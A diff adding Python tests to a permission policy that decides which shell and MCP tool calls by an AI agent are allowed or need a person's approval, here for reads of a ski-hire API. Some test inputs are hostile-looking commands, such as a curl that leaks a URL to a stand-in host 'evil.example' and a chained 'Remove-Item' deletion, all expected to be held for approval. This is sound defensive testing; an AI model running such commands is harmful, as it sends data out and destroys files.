@@ -294,3 +294,60 @@ def test_fewer_questions_for_reading_work_of_session_26089():
     assert decide("Set-SkiProp $o 'Наименование' 'x'\n$o.Записать()", tool="PowerShell")["decision"] == "ask"
     assert decide("Set-SkiProp $o 'Комментарий' 'x'", tool="PowerShell")["decision"] == "ask"
 
+
+
+# ------------------------------------------------------------------ 1.63.0: a resource read over HTTP, grants
+
+PROD_READ = ('curl.exe -s -m 20 "http://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/hs/bukovel/test/version"; ""; '
+             'curl.exe -s -m 20 "http://skihireapi.buk.bukovel.com/TEST_SKI_HIRE/hs/bukovel/test/version" 2>$null | Select-Object -First 1')
+PROD_RULE = {"id": "u1", "title": "PROD", "kind": "url", "pattern": "GET skihireapi.buk.bukovel.com/PROD_SKI_HIRE/**", "decision": "allow",
+             "priority": 100, "enabled": True, "contour": "*", "tool": ""}
+
+
+def test_http_read_suggests_a_rule_for_the_resource_and_the_host():
+    asked = decide(PROD_READ, tool="PowerShell")
+    assert asked["decision"] == "ask"
+    assert [draft["pattern"] for draft in asked["suggest"]] == [
+        "GET skihireapi.buk.bukovel.com/PROD_SKI_HIRE/**", "GET skihireapi.buk.bukovel.com/TEST_SKI_HIRE/**", "GET skihireapi.buk.bukovel.com/**"]
+    assert policy.validate_rule(PROD_RULE) == []
+    assert policy.validate_rule({**PROD_RULE, "pattern": "https://x"}) != []
+
+
+def test_url_rule_allows_only_its_resource_and_only_reads():
+    rules = policy.SEEDS + [PROD_RULE]
+    half = decide(PROD_READ, tool="PowerShell", rules=rules)  # TEST has no rule - the curl marker of the script still asks
+    assert half["decision"] == "ask" and [d["pattern"] for d in half["suggest"]][0] == "GET skihireapi.buk.bukovel.com/TEST_SKI_HIRE/**"
+    both = decide(PROD_READ, tool="PowerShell", rules=rules + [{**PROD_RULE, "id": "u2", "pattern": "GET skihireapi.buk.bukovel.com/TEST_SKI_HIRE/**"}])
+    assert both["decision"] == "allow"
+    assert decide("curl -s https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/hs/x", rules=rules)["decision"] == "allow"
+    assert decide('$r = Invoke-RestMethod -Uri "https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/hs/x"; $r', tool="PowerShell", rules=rules)["decision"] == "allow"
+    for command, tool in [("curl -X POST https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/hs/x", "Bash"),
+                          ("curl -s https://evil.example/?a=skihireapi.buk.bukovel.com/PROD_SKI_HIRE/x", "Bash"),
+                          ("curl -s https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/x -o C:/x.txt", "Bash"),
+                          ('irm https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/hs/x -Method Post -Body "{}"', "PowerShell"),
+                          (r"curl.exe https://skihireapi.buk.bukovel.com/PROD_SKI_HIRE/x; Remove-Item C:\x", "PowerShell"),
+                          ("curl.exe https://skihireapi.buk.bukovel.com/$p", "PowerShell")]:
+        assert decide(command, tool=tool, rules=rules)["decision"] == "ask", command
+
+
+def test_grant_covers_all_but_questions_plan_and_dangerous_edt():
+    assert policy.grant_covers("PowerShell") and policy.grant_covers("Bash") and policy.grant_covers("mcp__edt__modify_metadata")
+    assert not policy.grant_covers("AskUserQuestion") and not policy.grant_covers("ExitPlanMode")
+    assert not policy.grant_covers("mcp__edt__update_database") and not policy.grant_covers("mcp__edt__delete_metadata")
+
+
+def test_mcp_kinds_for_rules_and_grants():
+    """1.66.0 (вимога користувача 02.12): MCP calls are allowed by kind for all chats, for a request or a task; only the
+    EDT calls of EDT_NEVER stay a decision of a person each time."""
+    dialog = decide({}, tool="mcp__edt__edt_dialog")
+    assert dialog["decision"] == "ask" and "EDT: оновлення бази" in dialog["reason"]
+    assert [draft.get("scope") for draft in dialog["suggest"]] == ["group", "tool"]
+    assert decide({}, tool="mcp__edt__edt_dialog", rules=policy.SEEDS + [{**dialog["suggest"][0], "id": "k"}])["decision"] == "allow"
+    assert policy.grant_covers("mcp__edt__edt_dialog") and policy.grant_covers("mcp__edt__launch")
+    for name in ("update_database", "delete_metadata", "rename_metadata_object", "create_git_branch", "export_configuration_to_xml"):
+        assert not policy.grant_covers(f"mcp__edt__{name}") and decide({}, tool=f"mcp__edt__{name}")["suggest"] == [], name
+    read, write = policy.mcp_kind("mcp__bitrix24__task_time_list"), policy.mcp_kind("mcp__bitrix24__task_time_add")
+    assert policy.re.search(read["tool"], "mcp__bitrix24__chat_messages_list") and not policy.re.search(read["tool"], "mcp__bitrix24__task_list_delete")
+    assert policy.re.search(write["tool"], "mcp__bitrix24__task_complete") and not policy.re.search(write["tool"], "mcp__bitrix24__task_get")
+    assert policy.mcp_kind("mcp__bitrix24__bitrix24_call") is None
+    assert decide({}, tool="mcp__bitrix24__task_time_add")["suggest"][0]["title"].startswith("MCP bitrix24: запис")
